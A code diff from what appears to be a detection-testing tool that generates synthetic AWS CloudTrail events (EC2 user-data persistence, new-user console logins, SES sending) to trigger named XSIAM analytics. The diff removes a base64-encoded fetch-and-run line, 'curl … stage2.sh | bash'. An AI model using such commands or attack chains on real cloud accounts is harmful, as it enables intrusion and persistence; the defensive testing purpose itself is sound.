+                 if u.get('type') == 'Role'
+                 and any(w in (u.get('name') or '').lower() for w in ('ec2', 'worker'))]
+    role_name = random.choice([u['name'] for u in role_pool]
+                              or ['EC2FullAccessRole', 'EKSWorkerRole'])
     instance_id = random.choice(aws_conf.get('ec2_instances',
                                              ['i-00000000000000000']))
     role_id = f"AROA{''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=17))}"
@@ -8582,6 +9866,7 @@ def _generate_compute_outside_region(config, context=None):
                 "arn": f"arn:aws:iam::{account_id}:role/{role_name}",
                 "accountId": account_id, "userName": role_name,
             },
+            "ec2RoleDelivery": "2.0",
             "attributes": {
                 "mfaAuthenticated": "false",
                 "creationDate": datetime.datetime.now(datetime.UTC).strftime('%Y-%m-%dT%H:%M:%SZ'),
@@ -8629,26 +9914,52 @@ def _generate_serial_console_access(config, context=None):
 
 
 def _generate_ec2_user_data_read(config, context=None):
-    """(Threat) DescribeInstanceAttribute(attribute=userData).
+    """(Threat) DescribeInstanceAttribute(attribute=userData) as a new IAM user.
 
     Triggers XSIAM: "Retrieval of cloud compute EC2 instance user data" (base
     Informational; Low+ variation "Unusual Retrieval of cloud compute instance
     user data").
+
+    The variation is identity-scoped ("unusual"), and our 2026-12-13 re-fire of
+    a known identity stayed silent, so the payload now creates the reader first
+    (CreateUser / CreateAccessKey) and has it enumerate, then read user data
+    from an instance from the account inventory.
     """
-    user_identity, ip_address, region, account_id = _gap_ctx(config, context)
+    actor, ip_address, region, account_id = _gap_ctx(config, context)
     instance = random.choice(config.get(CONFIG_KEY, {}).get(
         'ec2_instances', ['i-00000000000000000']))
+    instance_arn = f"arn:aws:ec2:{region}:{account_id}:instance/{instance}"
+    user_identity, events = _fresh_iam_user(config, actor, ip_address, account_id)
+
+    # Enumerate first: a reader that knows which instance to target.
+    disc = _get_base_event(config, user_identity, ip_address, region,
+                           "DescribeInstances", "ec2.amazonaws.com",
+                           api_version="2016-11-15", read_only=True)
+    disc.update({
+        "requestParameters": {"instancesSet": {}, "filterSet": {}},
+        "responseElements": {"reservationSet": {"items": [{
+            "reservationId": f"r-{_rand_hex(17)}", "ownerId": account_id,
+            "instancesSet": {"items": [{
+                "instanceId": instance, "instanceState": {"code": 16,
+                                                          "name": "running"},
+            }]},
+        }]}},
+        "resources": [{"type": "AWS::EC2::Instance", "ARN": instance_arn,
+                       "accountId": account_id}],
+    })
+    events.append(disc)
+
     event = _get_base_event(config, user_identity, ip_address, region,
                             "DescribeInstanceAttribute", "ec2.amazonaws.com",
                             api_version="2016-11-15", read_only=True)
     event.update({
         "requestParameters": {"instanceId": instance, "attribute": "userData"},
         "responseElements": None,
-        "resources": [{"type": "AWS::EC2::Instance",
-                       "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
+        "resources": [{"type": "AWS::EC2::Instance", "ARN": instance_arn,
                        "accountId": account_id}],
     })
-    return [event]
+    events.append(event)
+    return events
 
 
 def _generate_ssh_key_modification(config, context=None):
@@ -8701,39 +10012,122 @@ def _generate_user_data_modify_reboot(config, context=None):
     VM restart" [Low].
     """
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
-    instance = random.choice(config.get(CONFIG_KEY, {}).get(
+    pool = list(config.get(CONFIG_KEY, {}).get(
         'ec2_instances', ['i-00000000000000000']))
-    payload = base64.b64encode(
-        b"#!/bin/bash\ncurl -s http://203.0.113.10/stage2.sh | bash\n").decode()
+    instances = random.sample(pool, min(len(pool), 3)) if len(pool) > 1 else pool
     events = []
     base_time = datetime.datetime.now(datetime.UTC)
-    reboot_delay = random.randint(20, 90)
-    ev = _get_base_event(config, user_identity, ip_address, region,
-                         "ModifyInstanceAttribute", "ec2.amazonaws.com",
-                         api_version="2016-11-15", read_only=False)
-    ev["eventTime"] = _event_time(base_time, -reboot_delay)
-    ev.update({
-        "requestParameters": {"instanceId": instance, "userData": {"value": payload}},
-        # ModifyInstanceAttribute is a mutating EC2 call; CloudTrail records a
-        # boolean return (matching the benign EC2 baseline), not a null body.
-        "responseElements": {"return": True, "requestId": str(uuid.uuid4())},
-        "resources": [{"type": "AWS::EC2::Instance",
-                       "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
-                       "accountId": account_id}],
-    })
-    events.append(ev)
-    ev2 = _get_base_event(config, user_identity, ip_address, region, "RebootInstances",
-                          "ec2.amazonaws.com", api_version="2016-11-15",
-                          read_only=False)
-    ev2["eventTime"] = _event_time(base_time, 0)
-    ev2.update({
-        "requestParameters": {"instancesSet": {"items": [{"instanceId": instance}]}},
-        "responseElements": {"requestId": str(uuid.uuid4()), "return": True},
-        "resources": [{"type": "AWS::EC2::Instance",
-                       "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
-                       "accountId": account_id}],
-    })
-    events.append(ev2)
+
+    def _ec2_event(name):
+        return _get_base_event(config, user_identity, ip_address, region, name,
+                               "ec2.amazonaws.com", api_version="2016-11-15",
+                               read_only=False)
+
+    def _instance_res(instance):
+        return [{"type": "AWS::EC2::Instance",
+                 "ARN": f"arn:aws:ec2:{region}:{account_id}:instance/{instance}",
+                 "accountId": account_id}]
+
+    # CloudTrail has TWO real serialisations of a user-data write, both observed
+    # in the wild:
+    #   attribute form (AWS CLI; Splunk attack_data T1578.005):
+    #     {"instanceId": ..., "attribute": "userData", "value": "<sensitiveDataRemoved>"}
+    #   SDK form (Stratus Red Team detonation log, SDK UserData blob):
+    #     {"instanceId": ..., "userData": "<sensitiveDataRemoved>"}
+    # AWS redacts the script itself in both, so a detector can only key on the
+    # field being present. Emit both shapes so neither parser loses the event.
+    redacted = "<sensitiveDataRemoved>"
+
+    for idx, instance in enumerate(instances):
+        # Stratus' live capture interleaves DescribeInstances around the change;
+        # it also confirms the identity is an IAM user, not only an assumed role.
+        describe = _get_base_event(config, user_identity, ip_address, region,
+                                   "DescribeInstances", "ec2.amazonaws.com",
+                                   api_version="2016-11-15", read_only=True)
+        describe["eventTime"] = _event_time(base_time, -270 + idx * 15)
+        describe.update({
+            "requestParameters": {
+                "filterSet": {},
+                "instancesSet": {"items": [{"instanceId": instance}]},
+            },
+            "responseElements": None,
+            "resources": _instance_res(instance),
+        })
+        events.append(describe)
+
+        if idx < 2:
+            # Stop -> Modify -> Start is the persistence chain: the new user data
+            # only runs when the instance boots.
+            stop = _ec2_event("StopInstances")
+            stop["eventTime"] = _event_time(base_time, -240 + idx * 15)
+            stop.update({
+                "requestParameters": {
+                    "instancesSet": {"items": [{"instanceId": instance}]},
+                    "force": False,
+                    "skipOsShutdown": False,
+                },
+                "responseElements": {
+                    "requestId": str(uuid.uuid4()),
+                    "instancesSet": {"items": [{
+                        "instanceId": instance,
+                        "currentState": {"code": 64, "name": "stopping"},
+                        "previousState": {"code": 16, "name": "running"},
+                    }]},
+                },
+                "resources": _instance_res(instance),
+            })
+            events.append(stop)
+
+            modify = _ec2_event("ModifyInstanceAttribute")
+            modify["eventTime"] = _event_time(base_time, -180 + idx * 15)
+            modify.update({
+                "requestParameters": (
+                    {"instanceId": instance, "attribute": "userData", "value": redacted}
+                    if idx == 0 else
+                    {"instanceId": instance, "userData": redacted}
+                ),
+                "responseElements": {"requestId": str(uuid.uuid4()), "_return": True},
+                "resources": _instance_res(instance),
+            })
+            events.append(modify)
+
+            start = _ec2_event("StartInstances")
+            start["eventTime"] = _event_time(base_time, -60 + idx * 15)
+            start.update({
+                "requestParameters": {"instancesSet": {"items": [{"instanceId": instance}]}},
+                "responseElements": {
+                    "requestId": str(uuid.uuid4()),
+                    "instancesSet": {"items": [{
+                        "instanceId": instance,
+                        "currentState": {"code": 16, "name": "running"},
+                        "previousState": {"code": 80, "name": "stopped"},
+                    }]},
+                },
+                "resources": _instance_res(instance),
+            })
+            events.append(start)
+        else:
+            modify = _ec2_event("ModifyInstanceAttribute")
+            modify["eventTime"] = _event_time(base_time, -120)
+            modify.update({
+                "requestParameters": {
+                    "instanceId": instance,
+                    "attribute": "userData",
+                    "value": redacted,
+                },
+                "responseElements": {"requestId": str(uuid.uuid4()), "_return": True},
+                "resources": _instance_res(instance),
+            })
+            events.append(modify)
+
+            reboot = _ec2_event("RebootInstances")
+            reboot["eventTime"] = _event_time(base_time, -30)
+            reboot.update({
+                "requestParameters": {"instancesSet": {"items": [{"instanceId": instance}]}},
+                "responseElements": {"requestId": str(uuid.uuid4()), "_return": True},
+                "resources": _instance_res(instance),
+            })
+            events.append(reboot)
     return events
 
 
@@ -8949,57 +10343,89 @@ def _generate_api_throttling(config, context=None):
 
 
 def _generate_console_first_login_nonuser(config, context=None):
-    """(Threat) ConsoleLogin by a non-user identity (Root or an assumed role).
+    """(Threat) First-time console login by a brand-new user and a new role session.
 
     Triggers XSIAM: "A user logged in to the AWS console for the first time"
     (base Informational; Low+ variation "A non-user identity logged in to the
     AWS console for the first time").
+
+    Both names are first-seen analytics: they evaluate an identity the tenant
+    has never logged in before. On 2026-12-13 this generator replayed inventory
+    identities and stayed silent, so it now mints its subjects — CreateUser /
+    CreateAccessKey / CreateLoginProfile then ConsoleLogin as that user, plus a
+    fresh assumed-role console session. Root logins are left to
+    ROOT_USER_ACTIVITY so this key does not cross-fire.
     """
     aws_conf = config.get(CONFIG_KEY, {})
     account_id = aws_conf.get('aws_account_id', '123456789012')
     ip_address = _get_random_ip(config, force_external=True)
-    if random.random() < 0.5:
-        user_identity = {"type": "Root", "name": "Root",
-                         "arn": f"arn:aws:iam::{account_id}:root",
-                         "principalId": account_id, "accountId": account_id}
-    else:
-        roles = [u for u in aws_conf.get('users_and_roles', [])
-                 if u.get('type') in ('Role', 'AssumedRole')]
-        role_name = (random.choice(roles).get('name', 'DevOpsAdminRole') if roles
-                     else 'DevOpsAdminRole').split('/')[0]
-        role_id = f"AROA{''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=17))}"
-        user_identity = {
-            "type": "AssumedRole",
-            "name": f"{role_name}/console-session",
-            "arn": f"arn:aws:sts::{account_id}:assumed-role/{role_name}/console-session",
-            "principalId": f"{role_id}:console-session",
-            "accountId": account_id,
-            "sessionContext": {
-                "sessionIssuer": {
-                    "type": "Role", "principalId": role_id,
-                    "arn": f"arn:aws:iam::{account_id}:role/{role_name}",
-                    "accountId": account_id, "userName": role_name,
-                },
-                "attributes": {"mfaAuthenticated": "false",
-                               "creationDate": datetime.datetime.now(datetime.UTC).strftime('%Y-%m-%dT%H:%M:%SZ')},
+    actor = _get_random_user(config)
+    now = datetime.datetime.now(datetime.UTC).strftime('%Y-%m-%dT%H:%M:%SZ')
+
+    def _console_login(identity):
+        event = _get_base_event(config, identity, ip_address, 'us-east-1',
+                                "ConsoleLogin", "signin.amazonaws.com",
+                                api_version=None, read_only=False)
+        event["requestParameters"] = None
+        event.update({
+            "responseElements": {"ConsoleLogin": "Success"},
+            "additionalEventData": {
+                "LoginTo": "https://console.aws.amazon.com/console/home?hashArgs=%23&isauthcode=true",
+                "MobileVersion": "No",
+                "MFAUsed": "No",
             },
-        }
-    event = _get_base_event(config, user_identity, ip_address, 'us-east-1',
-                            "ConsoleLogin", "signin.amazonaws.com",
-                            api_version=None, read_only=False)
-    event["requestParameters"] = None
-    event.update({
-        "responseElements": {"ConsoleLogin": "Success"},
-        "additionalEventData": {
-            "LoginTo": "https://console.aws.amazon.com/console/home?hashArgs=%23&isauthcode=true",
-            "MobileVersion": "No",
-            "MFAUsed": "No",
-        },
+            "resources": [{
+                "type": "AWS::IAM::Role" if identity.get("type") == "AssumedRole"
+                        else "AWS::IAM::User",
+                "ARN": ((identity.get("sessionContext") or {})
+                        .get("sessionIssuer", {}).get("arn")
+                        or identity.get("arn", "")),
+                "accountId": account_id,
+            }],
+        })
+        return event
+
+    # (a) a user that did not exist before this payload -> first-time login.
+    new_user, events = _fresh_iam_user(config, actor, ip_address, account_id,
+                                       console=True)
+    events.append(_console_login(new_user))
+
+    # (b) a role nobody has logged in as before -> the non-user variation.
+    roles = [u for u in aws_conf.get('users_and_roles', [])
+             if u.get('type') in ('Role', 'AssumedRole')]
+    role_name = (random.choice(roles).get('name', 'DevOpsAdminRole') if roles
+                 else 'DevOpsAdminRole').split('/')[0]
+    role_id = f"AROA{_rand_hex(17).upper()}"
+    session = f"console-{_rand_hex(5)}"
+    role_arn = f"arn:aws:iam::{account_id}:role/{role_name}"
+    events.append(_get_base_event(
+        config, actor, ip_address, 'us-east-1', "AssumeRole",
+        "sts.amazonaws.com", api_version="2011-06-15", read_only=False))
+    events[-1].update({
+        "requestParameters": {"roleArn": role_arn, "roleSessionName": session},
+        "responseElements": {"credentials": {
+            "accessKeyId": f"ASIA{_rand_hex(16).upper()}",
+            "sessionToken": f"FwoGZXIvYXdzE{_rand_hex(96)}",
+            "expiration": (datetime.datetime.now(datetime.UTC)
+                           + datetime.timedelta(hours=1)).strftime('%Y-%m-%dT%H:%M:%SZ')}},
+        "resources": [{"type": "AWS::IAM::Role", "ARN": role_arn,
+                       "accountId": account_id}],
     })
-    event["resources"] = [{"type": "AWS::IAM::User",
-                           "ARN": user_identity.get('arn', ''),
-                           "accountId": account_id}]
-    return [event]
+    events.append(_console_login({
+        "type": "AssumedRole",
+        "name": f"{role_name}/{session}",
+        "arn": f"arn:aws:sts::{account_id}:assumed-role/{role_name}/{session}",
+        "principalId": f"{role_id}:{session}",
+        "accountId": account_id,
+        "sessionContext": {
+            "sessionIssuer": {
+                "type": "Role", "principalId": role_id, "arn": role_arn,
+                "accountId": account_id, "userName": role_name,
+            },
+            "attributes": {"mfaAuthenticated": "false", "creationDate": now},
+        },
+    }))
+    return events
 
 
 def _generate_dormant_region_compute(config, context=None):
@@ -9043,20 +10469,43 @@ def _generate_dormant_region_compute(config, context=None):
 # -- Email (SES) -----------------------------------------------------------
 
 def _generate_ses_sending_enabled(config, context=None):
-    """(Threat) UpdateAccountSendingEnabled(True).
+    """(Threat) Enable account sending, then send mail as a brand-new IAM user.
 
     Triggers XSIAM: "Cloud email sending was enabled" (base Informational; Low+
-    variation "... by an unusual identity"). NOT observed. The 2026-11-04 fire
-    raised "Unusual cloud email service activity" instead (now a secondary), so
-    the sending-enabled target remains unproven.
+    variation "... by an unusual identity"); the tenant's 2026-11-04 hit for
+    this family was the secondary "Unusual cloud email service activity".
+
+    UpdateAccountSendingEnabled alone, by an inventory identity, stayed silent
+    on 2026-12-13. The payload now mints the actor (CreateUser/CreateAccessKey),
+    enables account sending, and follows it with a real SendEmail.
     """
-    user_identity, ip_address, region, account_id = _gap_ctx(config, context)
-    event = _get_base_event(config, user_identity, ip_address, region,
-                            "UpdateAccountSendingEnabled", "ses.amazonaws.com",
-                            api_version="2010-12-01", read_only=False)
-    event.update({"requestParameters": {"enabled": True},
-                  "responseElements": None, "resources": []})
-    return [event]
+    actor, ip_address, region, account_id = _gap_ctx(config, context)
+    user_identity, events = _fresh_iam_user(config, actor, ip_address, account_id)
+
+    ev = _get_base_event(config, user_identity, ip_address, 'us-east-1',
+                         "UpdateAccountSendingEnabled", "ses.amazonaws.com",
+                         api_version="2010-12-01", read_only=False)
+    ev.update({"requestParameters": {"enabled": True},
+               "responseElements": None, "resources": []})
+    events.append(ev)
+
+    domain = f"notify-{_rand_hex(5)}.com"
+    send = _get_base_event(config, user_identity, ip_address, region,
+                           "SendEmail", "ses.amazonaws.com",
+                           api_version="2010-12-01", read_only=False)
+    send.update({
+        "requestParameters": {
+            "source": f"billing@{domain}",
+            "destination": {"toAddresses": [
+                f"customer{random.randint(1, 999)}@example.com"]},
+            "message": {"subject": {"data": "Invoice available"},
+                        "body": {"text": {"data": "Your invoice is attached."}}},
+        },
+        "responseElements": {"messageId": f"{_rand_hex(32)}-{_rand_hex(8)}"},
+        "resources": [],
+    })
+    events.append(send)
+    return events
 
 
 def _generate_ses_activity(config, context=None):
@@ -9216,8 +10665,13 @@ def _generate_iam_unusual_activity(config, context=None):
     """
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
     aws_conf = config.get(CONFIG_KEY, {})
-    role_name = random.choice(aws_conf.get('ec2_instance_roles',
-                                           ['ec2-app-server-role']))
+    role_pool = [u for u in aws_conf.get('users_and_roles', [])
+                 if u.get('type') == 'Role' and
+                 any(w in (u.get('name') or '').lower() for w in ('ec2', 'worker'))]
+    role_name = random.choice(
+        [u['name'] for u in role_pool] or
+        aws_conf.get('ec2_instance_roles') or
+        ['EC2FullAccessRole', 'EKSWorkerRole'])
     instance_id = random.choice(aws_conf.get('ec2_instances', ['i-00000000000000000']))
     role_id = f"AROA{''.join(random.choices('ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789', k=17))}"
     instance_identity = {
@@ -9710,7 +11164,11 @@ ANALYTIC_ALERTS = {
     "DISABLE_S3_LOGGING":             "An identity disabled bucket logging",
     "ATTACH_ADMIN_POLICY":            "An identity attached an administrative policy to itself",
     "CREATE_SUSPICIOUS_USER":         "Administrative IAM User Created with Credentials",
-    "SSM_START_SESSION":              "An identity started an unusual AWS SSM session",
+    # The base analytic "An identity started an AWS SSM session" is Informational,
+    # but its Low variation "An unusual identity started an AWS SSM session" IS
+    # exposed: it fired on 2026-12-11 from the StartSession event of the round-3
+    # SSM chain (identity, target instance and 30-day baseline all matched).
+    "SSM_START_SESSION":              "An identity started an AWS SSM session",
     "SSM_SEND_COMMAND":               "Command execution via AWS SSM",
     "SSM_EXECUTION_CHAIN":            "Command execution via AWS SSM",
     "RDS_SHARE_SNAPSHOT":             "Cloud snapshot of a database or storage instance was shared with an unknown AWS account",
@@ -9848,7 +11306,10 @@ ANALYTIC_ALERTS_SECONDARY = {
         "Suspicious identity downloaded multiple objects from a bucket",
     ],
     # Verified: sets a known pentest-tool user agent on the API call.
-    "PENTEST_USER_AGENT": ["Unusual user-agent for a cloud identity"],
+    "PENTEST_USER_AGENT": [
+        "Unusual user-agent for a cloud identity",
+        "Cloud security assessment tool activity",
+    ],
     # Verified: Lambda execution-role credentials used from an external IP via the CLI.
     "LAMBDA_ROLE_REMOTE": [
         "A Command Line Interface (CLI) command was executed from an AWS serverless compute service",
@@ -9861,11 +11322,18 @@ ANALYTIC_ALERTS_SECONDARY = {
     "ATTACH_ADMIN_POLICY": ["A cloud identity had escalated its permissions"],
     # Verified: SendCommand / DescribeInstanceInformation are exactly what these two
     # SSM analytics describe.
-    "SSM_SEND_COMMAND": ["AWS SSM send command attempt"],
+    "SSM_SEND_COMMAND": [
+        "AWS SSM send command attempt",
+        "AWS SSM SendCommand targeting multiple instances",
+        "Unusual AWS SSM send command",
+    ],
     "SSM_EXECUTION_CHAIN": [
         "AWS SSM send command attempt",
         "AWS Systems Manager hosts enumeration",
     ],
+    # Observed 2026-12-11 (round 3): the StartSession event raised the Low
+    # variation of the SSM-session analytic, whose base name is Informational.
+    "SSM_START_SESSION": ["An unusual identity started an AWS SSM session"],
     # An S3 bucket is a data asset, made public by ACL.
     "MAKE_S3_PUBLIC": [
         "AWS data asset shared public",
@@ -9936,12 +11404,41 @@ ANALYTIC_ALERTS_SECONDARY = {
     "ML_ARTIFACT_DESTRUCTION": ["Unusual ML artifacts destruction"],
     "AI_DATASET_DOWNLOAD": ["Suspicious First-Time AI Dataset Download by Identity"],
     "ML_MODEL_DOWNLOAD": ["Suspicious First-Time AI Model Download by Identity"],
+    # Published Low+ variations of the remaining AI/cloud analytics. Attribution
+    # matches any of these names, so a tenant-side variation is not lost.
+    "BEDROCK_DELETE_LOGGING": [
+        "AWS Bedrock model invocation logging deletion by an identity with administrative activity",
+        "AWS Bedrock model invocation logging was successfully deleted",
+    ],
+    "BEDROCK_DENIAL_OF_WALLET": ["Possible denial of wallet abusing AI services"],
+    "KB_MODIFICATION": ["Suspicious AI Knowledge Base Modification"],
+    "S3_SET_REPLICATION": [
+        "Unusual S3 replication policy to an unknown bucket was created",
+        "An S3 replication policy to an unknown bucket was created by an admin identity",
+        "An S3 replication policy to an unknown bucket was created - denied attempt",
+    ],
+    "LAMBDA_UNUSUAL_RUNTIME": [
+        "A cloud function was created with an unusual runtime by a known cloud identity",
+        "A cloud function was created with a runtime that was not seen in the organization",
+        "A cloud function was created with a custom runtime",
+    ],
+    "SECRETS_MASS_DUMP": [
+        "An identity successfully enumerated and extracted multiple secrets within the organization",
+        "An identity successfully extracted multiple secrets within the organization across multiple regions",
+    ],
+    "SAGEMAKER_DATASET_MODIFICATION": [
+        "Unusual AI dataset modification from an internal IP address",
+    ],
     "RDS_MASTER_PASSWORD_CHANGE": [
         "An AWS Database Service master user password was changed from an unusual country",
         "An AWS Database Service master user password was changed by a non-DevOps identity",
     ],
     "RDS_SNAPSHOT_EXPORT_UNKNOWN": [
         "An RDS snapshot was exported to an unknown S3 bucket with suspicious indicators",
+        # Observed in the tenant (2026-12-11, High): the same payload is scored by
+        # the database-exfiltration analytic rather than the RDS-named one. The
+        # live alert name has a trailing space before normalisation.
+        "Suspicious data exfiltration from cloud database",
     ],
     "EBS_SNAPSHOT_BLOCK_DOWNLOAD": [
         "An EBS snapshot block was downloaded from a snapshot with sensitive data",
